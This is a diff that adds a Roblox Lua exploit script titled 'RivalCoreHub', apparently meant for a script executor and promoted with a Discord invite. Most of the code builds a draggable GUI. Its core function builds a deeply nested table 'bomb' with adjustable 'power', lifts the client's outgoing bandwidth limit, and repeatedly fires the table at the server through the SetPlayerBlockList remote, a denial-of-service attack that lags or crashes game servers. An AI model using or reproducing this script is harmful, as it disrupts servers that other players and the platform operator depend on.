@@ -1,0 +1,450 @@
+local Players = game:GetService("Players")
+local UserInputService = game:GetService("UserInputService")
+local NetworkClient = game:GetService("NetworkClient")
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+local oldGui = playerGui:FindFirstChild("RivalCoreHub")
+if oldGui then oldGui:Destroy() end
+
+--// VARIABLES
+local running = false
+local guiLocked = false
+local currentPower = 97000
+local currentKeybind = "R"
+local spamThread = nil
+local bomb = nil
+
+--// BOMB BUILDER
+local DEPTH = 186
+local function buildBomb(power)
+	local maintable, spammedtable = {}, {}
+	table.insert(spammedtable, {})
+	local z = spammedtable[1]
+	for _ = 1, DEPTH do local t = {}; table.insert(z, t); z = t end
+	local maxRep = math.floor(power / (DEPTH + 2))
+	for _ = 1, maxRep do table.insert(maintable, spammedtable) end
+	return maintable
+end
+
+--// GUI CREATION
+local gui = Instance.new("ScreenGui")
+gui.Name = "RivalCoreHub"
+gui.ResetOnSpawn = false
+gui.IgnoreGuiInset = true
+gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+gui.Parent = playerGui
+
+local main = Instance.new("Frame")
+main.Name = "Main"
+main.Size = UDim2.fromOffset(420, 280)
+main.BackgroundColor3 = Color3.fromRGB(6, 0, 0)
+main.BorderSizePixel = 0
+main.Active = true
+main.ClipsDescendants = false
+main.Parent = gui
+
+local scale = Instance.new("UIScale")
+scale.Name = "AutoScale"
+scale.Scale = 1
+scale.Parent = main
+
+local mainCorner = Instance.new("UICorner")
+mainCorner.CornerRadius = UDim.new(0, 10)
+mainCorner.Parent = main
+
+local mainStroke = Instance.new("UIStroke")
+mainStroke.Color = Color3.fromRGB(200, 30, 30)
+mainStroke.Thickness = 1.5
+mainStroke.Parent = main
+
+local function makeCorner(parent, radius)
+	local c = Instance.new("UICorner")
+	c.CornerRadius = UDim.new(0, radius)
+	c.Parent = parent
+	return c
+end
+
+--// TOP BAR
+local topBar = Instance.new("Frame")
+topBar.Name = "TopBar"
+topBar.Size = UDim2.new(1, 0, 0, 46)
+topBar.Position = UDim2.fromOffset(0, 0)
+topBar.BackgroundColor3 = Color3.fromRGB(15, 0, 0)
+topBar.BorderSizePixel = 0
+topBar.Parent = main
+makeCorner(topBar, 10)
+
+local topFix = Instance.new("Frame")
+topFix.Size = UDim2.new(1, 0, 0, 14)
+topFix.Position = UDim2.new(0, 0, 1, -14)
+topFix.BackgroundColor3 = Color3.fromRGB(15, 0, 0)
+topFix.BorderSizePixel = 0
+topFix.Parent = topBar
+
+-- TITLE
+local title = Instance.new("TextLabel")
+title.Name = "Title"
+title.Position = UDim2.fromOffset(14, 0)
+title.Size = UDim2.fromOffset(200, 46)
+title.BackgroundTransparency = 1
+title.Text = "RivalCoreHub"
+title.TextColor3 = Color3.fromRGB(255, 40, 40)
+title.TextSize = 20
+title.Font = Enum.Font.GothamBold
+title.TextXAlignment = Enum.TextXAlignment.Left
+title.TextYAlignment = Enum.TextYAlignment.Center
+title.Parent = topBar
+
+-- PC BUTTON (green pill)
+local pcButton = Instance.new("TextButton")
+pcButton.Name = "PCButton"
+pcButton.Position = UDim2.fromOffset(232, 10)
+pcButton.Size = UDim2.fromOffset(50, 26)
+pcButton.BackgroundColor3 = Color3.fromRGB(28, 0, 0)
+pcButton.BorderSizePixel = 0
+pcButton.Text = "PC"
+pcButton.TextColor3 = Color3.fromRGB(0, 255, 80)
+pcButton.TextSize = 15
+pcButton.Font = Enum.Font.GothamBold
+pcButton.AutoButtonColor = false
+pcButton.Parent = topBar
+makeCorner(pcButton, 6)
+
+-- UNLOCK BUTTON
+local unlockButton = Instance.new("TextButton")
+unlockButton.Name = "UnlockButton"
+unlockButton.Position = UDim2.fromOffset(290, 10)
+unlockButton.Size = UDim2.fromOffset(64, 26)
+unlockButton.BackgroundColor3 = Color3.fromRGB(28, 0, 0)
+unlockButton.BorderSizePixel = 0
+unlockButton.Text = "Unlock"
+unlockButton.TextColor3 = Color3.fromRGB(245, 245, 245)
+unlockButton.TextSize = 14
+unlockButton.Font = Enum.Font.GothamBold
+unlockButton.AutoButtonColor = false
+unlockButton.Parent = topBar
+makeCorner(unlockButton, 6)
+
+-- MINUS BUTTON
+local minusButton = Instance.new("TextButton")
+minusButton.Name = "MinusButton"
+minusButton.Position = UDim2.fromOffset(362, 10)
+minusButton.Size = UDim2.fromOffset(24, 26)
+minusButton.BackgroundColor3 = Color3.fromRGB(28, 0, 0)
+minusButton.BorderSizePixel = 0
+minusButton.Text = "-"
+minusButton.TextColor3 = Color3.fromRGB(245, 245, 245)
+minusButton.TextSize = 20
+minusButton.Font = Enum.Font.GothamBold
+minusButton.AutoButtonColor = false
+minusButton.Parent = topBar
+makeCorner(minusButton, 6)
+
+-- PLUS BUTTON
+local plusButton = Instance.new("TextButton")
+plusButton.Name = "PlusButton"
+plusButton.Position = UDim2.fromOffset(390, 10)
+plusButton.Size = UDim2.fromOffset(24, 26)
+plusButton.BackgroundColor3 = Color3.fromRGB(28, 0, 0)
+plusButton.BorderSizePixel = 0
+plusButton.Text = "+"
+plusButton.TextColor3 = Color3.fromRGB(245, 245, 245)
+plusButton.TextSize = 20
+plusButton.Font = Enum.Font.GothamBold
+plusButton.AutoButtonColor = false
+plusButton.Parent = topBar
+makeCorner(plusButton, 6)
+
+--// STATUS BOX
+local statusBox = Instance.new("TextButton")
+statusBox.Name = "StatusBox"
+statusBox.Size = UDim2.new(1, -24, 0, 46)
+statusBox.Position = UDim2.fromOffset(12, 58)
+statusBox.BackgroundColor3 = Color3.fromRGB(15, 0, 0)
+statusBox.BorderSizePixel = 0
+statusBox.Text = ""
+statusBox.AutoButtonColor = false
+statusBox.Parent = main
+makeCorner(statusBox, 8)
+
+local statusText = Instance.new("TextLabel")
+statusText.Name = "StatusText"
+statusText.Size = UDim2.fromScale(1, 1)
+statusText.BackgroundTransparency = 1
+statusText.Text = "STATUS: DISABLED"
+statusText.TextColor3 = Color3.fromRGB(200, 200, 200)
+statusText.TextSize = 19
+statusText.Font = Enum.Font.GothamBold
+statusText.Parent = statusBox
+
+--// POWER SECTION
+local powerLabel = Instance.new("TextLabel")
+powerLabel.Name = "PowerLabel"
+powerLabel.Position = UDim2.fromOffset(14, 115)
+powerLabel.Size = UDim2.fromOffset(100, 20)
+powerLabel.BackgroundTransparency = 1
+powerLabel.Text = "Power:"
+powerLabel.TextColor3 = Color3.fromRGB(200, 50, 50)
+powerLabel.TextSize = 16
+powerLabel.Font = Enum.Font.GothamBold
+powerLabel.TextXAlignment = Enum.TextXAlignment.Left
+powerLabel.Parent = main
+
+local powerBox = Instance.new("TextBox")
+powerBox.Name = "PowerBox"
+powerBox.Size = UDim2.new(1, -24, 0, 38)
+powerBox.Position = UDim2.fromOffset(12, 138)
+powerBox.BackgroundColor3 = Color3.fromRGB(15, 0, 0)
+powerBox.BorderSizePixel = 0
+powerBox.Text = tostring(currentPower)
+powerBox.TextColor3 = Color3.fromRGB(255, 60, 60)
+powerBox.TextSize = 17
+powerBox.Font = Enum.Font.GothamBold
+powerBox.ClearTextOnFocus = false
+powerBox.Parent = main
+makeCorner(powerBox, 8)
+
+local rangeText = Instance.new("TextLabel")
+rangeText.Name = "RangeText"
+rangeText.Position = UDim2.fromOffset(12, 178)
+rangeText.Size = UDim2.new(1, -24, 0, 14)
+rangeText.BackgroundTransparency = 1
+rangeText.Text = "10k-500k"
+rangeText.TextColor3 = Color3.fromRGB(70, 20, 20)
+rangeText.TextSize = 12
+rangeText.Font = Enum.Font.GothamBold
+rangeText.Parent = main
+
+--// KEYBIND SECTION
+local keybindLabel = Instance.new("TextLabel")
+keybindLabel.Name = "KeybindLabel"
+keybindLabel.Position = UDim2.fromOffset(14, 218)
+keybindLabel.Size = UDim2.fromOffset(100, 30)
+keybindLabel.BackgroundTransparency = 1
+keybindLabel.Text = "Keybind:"
+keybindLabel.TextColor3 = Color3.fromRGB(200, 50, 50)
+keybindLabel.TextSize = 16
+keybindLabel.Font = Enum.Font.GothamBold
+keybindLabel.TextXAlignment = Enum.TextXAlignment.Left
+keybindLabel.Parent = main
+
+local keybindButton = Instance.new("TextButton")
+keybindButton.Name = "KeybindButton"
+keybindButton.Size = UDim2.fromOffset(90, 34)
+keybindButton.Position = UDim2.fromOffset(318, 216)
+keybindButton.BackgroundColor3 = Color3.fromRGB(15, 0, 0)
+keybindButton.BorderSizePixel = 0
+keybindButton.Text = currentKeybind
+keybindButton.TextColor3 = Color3.fromRGB(255, 60, 60)
+keybindButton.TextSize = 17
+keybindButton.Font = Enum.Font.GothamBold
+keybindButton.AutoButtonColor = false
+keybindButton.Parent = main
+makeCorner(keybindButton, 8)
+
+--// DISCORD LINK
+local discordBtn = Instance.new("TextButton")
+discordBtn.Name = "DiscordLink"
+discordBtn.Size = UDim2.new(1, -24, 0, 30)
+discordBtn.Position = UDim2.fromOffset(12, 244)
+discordBtn.BackgroundColor3 = Color3.fromRGB(10, 0, 0)
+discordBtn.BorderSizePixel = 0
+discordBtn.Text = "discord.gg/BHBdp5BzZj"
+discordBtn.TextColor3 = Color3.fromRGB(180, 50, 50)
+discordBtn.TextSize = 14
+discordBtn.Font = Enum.Font.GothamBold
+discordBtn.AutoButtonColor = false
+discordBtn.Parent = main
+makeCorner(discordBtn, 6)
+local discordStroke = Instance.new("UIStroke")
+discordStroke.Color = Color3.fromRGB(200, 30, 30)
+discordStroke.Thickness = 1
+discordStroke.Transparency = 0.5
+discordStroke.Parent = discordBtn
+
+discordBtn.MouseButton1Click:Connect(function()
+	setclipboard("https://discord.gg/BHBdp5BzZj")
+	discordBtn.Text = "âœ“ COPIED!"
+	discordBtn.TextColor3 = Color3.fromRGB(0, 255, 80)
+	task.delay(1.5, function()
+		discordBtn.Text = "discord.gg/BHBdp5BzZj"
+		discordBtn.TextColor3 = Color3.fromRGB(180, 50, 50)
+	end)
+end)
+
+discordBtn.MouseEnter:Connect(function()
+	discordBtn.TextColor3 = Color3.fromRGB(255, 80, 80)
+end)
+discordBtn.MouseLeave:Connect(function()
+	if discordBtn.Text ~= "âœ“ COPIED!" then
+		discordBtn.TextColor3 = Color3.fromRGB(180, 50, 50)
+	end
+end)
+
+--// LAYOUT / SCALE
+local function updateLayout()
+	local camera = workspace.CurrentCamera
+	if not camera then return end
+
+	local viewport = camera.ViewportSize
+	local landscape = viewport.X > viewport.Y
+
+	if landscape then
+		local s = math.clamp(viewport.Y / 1080, 0.5, 0.75)
+		scale.Scale = s
+		main.Position = UDim2.fromOffset(20, math.floor(viewport.Y - (280 * s) - 80))
+	else
+		local s = math.clamp((viewport.X - 30) / 420, 0.5, 1)
+		scale.Scale = s
+		main.Position = UDim2.fromOffset(
+			math.floor((viewport.X - 420 * s) / 2),
+			math.floor(viewport.Y * 0.32)
+		)
+	end
+end
+
+updateLayout()
+if workspace.CurrentCamera then
+	workspace.CurrentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(updateLayout)
+end
+
+--// DRAG
+local dragging = false
+local dragStart, startPosition
+
+topBar.InputBegan:Connect(function(input)
+	if guiLocked then return end
+	if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+		dragging = true
+		dragStart = input.Position
+		startPosition = main.Position
+		input.Changed:Connect(function()
+			if input.UserInputState == Enum.UserInputState.End then
+				dragging = false
+			end
+		end)
+	end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+	if guiLocked then return end
+	if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+		local delta = input.Position - dragStart
+		main.Position = UDim2.fromOffset(startPosition.X.Offset + delta.X, startPosition.Y.Offset + delta.Y)
+	end
+end)
+
+--// LOGIC
+local function startSpamLoop()
+	bomb = buildBomb(currentPower)
+	local rrs = game:FindFirstChild("RobloxReplicatedStorage")
+	local remote = rrs and rrs:FindFirstChild("SetPlayerBlockList")
+	if not remote then
+		warn("[RivalCoreHub] SetPlayerBlockList not found")
+		return
+	end
+	spamThread = task.spawn(function()
+		while running do
+			pcall(function() remote:FireServer(bomb) end)
+			task.wait(0.125)
+		end
+	end)
+end
+
+local function stopSpamLoop()
+	if spamThread then pcall(function() task.cancel(spamThread) end) end
+	bomb = nil
+	spamThread = nil
+end
+
+local function updateVisualState()
+	if running then
+		statusText.Text = "STATUS: ENABLED"
+		statusText.TextColor3 = Color3.fromRGB(0, 255, 80)
+	else
+		statusText.Text = "STATUS: DISABLED"
+		statusText.TextColor3 = Color3.fromRGB(200, 200, 200)
+	end
+end
+
+local function toggleStatus()
+	running = not running
+	updateVisualState()
+	if running then
+		pcall(function() NetworkClient:SetOutgoingKBPSLimit(math.huge) end)
+		startSpamLoop()
+	else
+		stopSpamLoop()
+		pcall(function() NetworkClient:SetOutgoingKBPSLimit(0) end)
+	end
+end
+
+local function toggleGuiLock()
+	guiLocked = not guiLocked
+	if guiLocked then
+		unlockButton.Text = "Lock"
+		unlockButton.TextColor3 = Color3.fromRGB(0, 255, 80)
+		dragging = false
+	else
+		unlockButton.Text = "Unlock"
+		unlockButton.TextColor3 = Color3.fromRGB(245, 245, 245)
+	end
+end
+
+--// CONNECTIONS
+unlockButton.MouseButton1Click:Connect(toggleGuiLock)
+statusBox.MouseButton1Click:Connect(toggleStatus)
+
+minusButton.MouseButton1Click:Connect(function()
+	main.Visible = false
+end)
+
+plusButton.MouseButton1Click:Connect(function()
+	main.Visible = true
+end)
+
+powerBox.FocusLost:Connect(function()
+	local num = tonumber(powerBox.Text)
+	if num then
+		currentPower = math.clamp(num, 10000, 500000)
+		powerBox.Text = tostring(currentPower)
+		if running then
+			stopSpamLoop()
+			startSpamLoop()
+		end
+	else
+		powerBox.Text = tostring(currentPower)
+	end
+end)
+
+--// KEYBIND LISTENER
+local listeningKeybind = false
+
+keybindButton.MouseButton1Click:Connect(function()
+	if listeningKeybind then return end
+	listeningKeybind = true
+	keybindButton.Text = "..."
+	keybindButton.TextColor3 = Color3.fromRGB(255, 200, 80)
+end)
+
+UserInputService.InputBegan:Connect(function(input, gameProcessed)
+	if gameProcessed then return end
+	if listeningKeybind then
+		if input.UserInputType == Enum.UserInputType.Keyboard then
+			currentKeybind = input.KeyCode.Name
+			keybindButton.Text = currentKeybind
+			keybindButton.TextColor3 = Color3.fromRGB(255, 60, 60)
+			listeningKeybind = false
+		end
+		return
+	end
+	local success, keyCode = pcall(function() return Enum.KeyCode[currentKeybind] end)
+	if success and input.KeyCode == keyCode then
+		toggleStatus()
+	end
+end)
+
+print("RivalCoreHub Loaded")
+print("discord.gg/BHBdp5BzZj")
